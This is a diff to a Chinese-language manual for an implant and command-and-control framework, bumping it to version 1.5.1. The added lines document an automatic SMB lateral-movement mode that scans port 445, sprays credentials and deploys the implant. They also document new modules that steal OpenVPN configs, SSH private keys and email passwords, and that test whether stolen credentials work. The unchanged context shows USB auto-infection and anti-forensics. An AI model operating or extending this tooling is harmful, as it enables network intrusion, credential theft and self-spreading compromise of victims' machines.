@@ -1,6 +1,6 @@
 # 倚天剑 · 完整使用手册
 
-> 当前版本：1.5.0 · [返回 README](../README.md) · [架构与分层](architecture.md) · [API v2](api-v2.md)
+> 当前版本：1.5.1 · [返回 README](../README.md) · [架构与分层](architecture.md) · [API v2](api-v2.md)
 
 ## 目录
 
@@ -469,7 +469,8 @@ shell cmd="wmic product get name,version" timeout=120
 |---|---|---|
 | `spread` | `mode=lan` | 扫本机 /24 网段存活主机 + 开放端口 |
 | `spread` | `mode=usb` | 启动 U 盘插入监控，插上就自动投放副本 |
-| `spread` | `mode=smb host= user= pass=` | 凭据复用 + 远程计划任务 |
+| `spread` | `mode=smb host= user= pass= [method=auto\|schtasks\|sc\|wmi]` | 凭据复用 + 远程执行（schtasks → sc → wmi 回退） |
+| `spread` | `mode=auto [cidr=] [creds=user:pass;...] [creds_file=] [max_hosts=] [max_creds=]` | 扫 445 → 当前会话/凭据列表逐条 net use → 成功后投递并拉起；单机尝试数受限，避免锁号 |
 
 `usb` 模式是常驻的：命令返回后监控线程还在跑，之后每次插 U 盘都会自动投放。
 
@@ -517,10 +518,10 @@ shell cmd="wmic product get name,version" timeout=120
 | 包名 | 提供命令 | 内容 |
 |---|---|---|
 | `net` | `portscan` `arp` `netstat` `route` | 网络侦察 |
-| `cred` | `wifi` `cmdkey` `browser` | WiFi 密码 / 凭据管理器 / 浏览器 Login Data |
+| `cred` | `wifi` `cmdkey` `browser` `vpn` `sshkeys` `email` `secrets` `credall` `mailtest` `sshcheck` | WiFi/凭据管理器/浏览器 + OpenVPN 配置与密码 + OpenSSH 私钥 + 邮箱账号/密码库 + 本地凭据文件；`mailtest`/`sshcheck` 验证账号密码或私钥能否登录 |
 | `av` | `av` `firewall` `defender` `exclude` | 杀软列表 / 防火墙 / Defender 排除项 |
 | `ui` | `msgbox` `open` `wallpaper` | 弹窗 / 打开 URL / 换壁纸 |
-| `spread` | `lan` `usb` `smb` | 横向传播 |
+| `spread` | `lan` `usb` `smb` `lateral` | 横向传播（`lateral` 为自动 445 探测 + 凭据喷洒 + SMB 投放） |
 | `reg` | `regread` `regwrite` `regdel` | 注册表读写删 |
 | `collect` | `collect` | 情报收集（主机/软件/自启动/服务/USB 历史/凭据线索） |
 
@@ -768,6 +769,9 @@ python -m yitian.server.cli extend <会话ID> collect -w  # 现在能跑 collect
 ④ 摸清环境
    extend <sid> net -w           内网有什么
    extend <sid> cred -w          有没有存着的凭据
+   vpn / sshkeys / email / secrets / credall   OpenVPN / SSH 私钥 / 邮箱 / 本地凭据文件
+   mailtest host=imap.example.com user=a@b.com pass=xxx   验证邮箱账号密码
+   sshcheck host=10.0.0.5 user=root key=/root/.ssh/id_rsa 验证 SSH 私钥登录
    extend <sid> av -w            什么杀软、排除项开了没
    ↓
 ⑤ 情报收集（落盘成 JSON，方便后续分析）
@@ -776,6 +780,7 @@ python -m yitian.server.cli extend <会话ID> collect -w  # 现在能跑 collect
 ⑥ 横向
    spread mode=lan               先扫，看有哪些活机器
    spread mode=smb host=10.0.0.5 user=admin pass=xxx
+   spread mode=auto creds=Administrator:P@ssw0rd   # 扫 445 + 当前会话/凭据喷洒 + 自动投放
    ↓
 ⑦ 子节点上线（relay 传输）
    ↓
@@ -786,8 +791,8 @@ python -m yitian.server.cli extend <会话ID> collect -w  # 现在能跑 collect
 判断点：
 
 - 第 ③ 步不是必做。`whoami /priv` 显示已是 `High Mandatory Level` 就不用提
-- 第 ④ 步的 `cred` 包最容易出成果：WiFi 密码、cmdkey 存的口令、浏览器保存的密码
-- 第 ⑥ 步的 `spread smb` 需要已有凭据。没凭据就先做 ④
+- 第 ④ 步的 `cred` 包最容易出成果：WiFi 密码、cmdkey 存的口令、浏览器保存的密码、OpenVPN 配置与账号密码、OpenSSH 私钥、Thunderbird 邮箱密码（`loot what=thunderbird`）
+- 第 ⑥ 步的 `spread smb` 需要已有凭据；`spread mode=auto creds=user:pass;...` 会自动探测 445 并逐条复用；C# 轨也可用 `lateral`。没凭据就先做 ④
 - 第 ⑦ 步的子节点用 `relay` 传输，不直接连 team server
 
 ## 4.6 反取证的时机
@@ -1305,7 +1310,7 @@ yitian/
 │   ├── agent.py            植入体：4 种传输 + Executor + 主循环
 │   └── ops.py              自运维：持久化 / 隐藏迁移 / 自毁 / 传播
 spec/                       协议单一事实来源 protocol.json + 黄金向量 test_vectors.json
-tests/                      47 个测试套件
+tests/                      48 个测试套件
 tools/                      运维与调试脚本
 tools/codegen/              gen_protocol.py：读 spec 生成三端协议常量（--check 给 CI）
 tools/lock_deps.py          依赖锁文件生成（requirements*.lock，--check 校验）
@@ -1591,7 +1596,7 @@ Get-ChildItem tests\test_*.py | ForEach-Object {
 }
 ```
 
-全量 47 个套件由 `tests/helpers/runall.py` 统一运行，下面列主要套件：
+全量 48 个套件由 `tests/helpers/runall.py` 统一运行，下面列主要套件：
 
 | 套件 | 覆盖 |
 |---|---|
